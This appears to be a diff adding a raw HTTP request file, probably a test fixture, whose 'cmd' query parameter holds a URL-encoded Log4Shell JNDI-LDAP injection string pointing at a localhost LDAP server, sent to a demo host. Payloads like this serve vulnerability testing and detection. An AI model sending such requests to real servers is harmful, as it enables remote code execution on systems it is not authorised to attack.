@@ -1,0 +1,4 @@
+GET /a?cmd=%24%7Bjndi%3Aldap%3A%2F%2F127.0.0.1%3A1389%2Fa%7D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
